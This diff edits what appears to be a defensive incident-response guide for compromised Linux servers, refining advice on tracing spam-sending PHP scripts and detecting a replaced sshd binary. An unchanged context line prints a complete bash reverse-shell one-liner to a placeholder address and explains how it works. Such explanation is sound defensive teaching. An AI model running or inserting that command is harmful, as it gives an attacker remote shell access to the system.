@@ -1329,9 +1329,9 @@ bash -i >& /dev/tcp/198.51.100.7/443 0>&1
 
 This is a **reverse shell**. The server calls the attacker, and gives them a shell. `bash -i` is a shell for typing. `/dev/tcp/ADDRESS/PORT` is a trick of Bash: it opens a network connection. All three channels go through it. Rules against connections from outside do not help, because this one goes **out**. The port 443 was chosen because it is nearly always open and looks like normal web traffic. The attacker has the rights of the service. So a service without `User=` gives away root.
 
-**The server sends spam.** Hold the mails, but do not delete them, because they are evidence. `mailq` shows the queue, and `sudo postcat -q ID` shows one mail with its header. With PHP, the line `X-PHP-Originating-Script` even names the script. Then compare the times with the POST requests in the log of the web server, and look for new files in the web directory.
+**The server sends spam.** Hold the mails, but do not delete them, because they are evidence. `mailq` shows the queue, and `sudo postcat -q ID` shows one mail with its header. With PHP, the line `X-PHP-Originating-Script` even names the script, but only if `mail.add_x_header = On` was set in `php.ini` before. The usual value is `Off`. Then compare the times with the POST requests in the log of the web server, and look for new files in the web directory.
 
-**`sshd` itself was exchanged.** `dpkg -V openssh-server` shows a `5` beside `/usr/sbin/sshd`: another checksum. Such a program can write down each password and let the attacker in without a line in the log. So all passwords that were typed there count as stolen. Nobody logs in there any more with a password or with agent forwarding.
+**`sshd` itself was exchanged.** `dpkg -V openssh-server` shows a `5` (another checksum) beside `/usr/sbin/sshd`, or beside `sshd-session` or `sshd-auth` in `/usr/lib/openssh/`. In new versions, these two handle the password. Such a program can write down each password and let the attacker in without a line in the log. So all passwords that were typed there count as stolen. Nobody logs in there any more with a password or with agent forwarding.
 
 ## Worked example
 
